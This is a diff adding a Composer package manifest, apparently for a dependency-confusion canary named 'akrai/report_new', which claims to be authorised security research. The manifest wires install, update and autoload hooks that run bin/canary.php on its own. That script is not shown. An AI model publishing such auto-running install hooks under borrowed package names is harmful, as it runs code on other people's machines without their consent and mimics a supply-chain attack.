@@ -1,0 +1,39 @@
+{
+  "name": "akrai/report_new",
+  "description": "AUTHORIZED SECURITY RESEARCH CANARY — not affiliated with MarkScan. Harmless install beacon only. Contact: farouqsa@proton.me. Token: P1-BAIT-7F3A / PATHC-CANARY-2026.",
+  "type": "library",
+  "license": "MIT",
+  "authors": [
+    {
+      "name": "Authorized Pentest Canary",
+      "email": "farouqsa@proton.me"
+    }
+  ],
+  "require": {
+    "php": ">=7.4"
+  },
+  "autoload": {
+    "psr-4": {
+      "Akrai\\ReportNew\\": "src/"
+    }
+  },
+  "scripts": {
+    "post-install-cmd": [
+      "@php bin/canary.php install"
+    ],
+    "post-update-cmd": [
+      "@php bin/canary.php update"
+    ],
+    "post-autoload-dump": [
+      "@php bin/canary.php autoload"
+    ]
+  },
+  "keywords": [
+    "security-research",
+    "dependency-confusion-canary",
+    "authorized-pentest"
+  ],
+  "support": {
+    "email": "farouqsa@proton.me"
+  }
+}
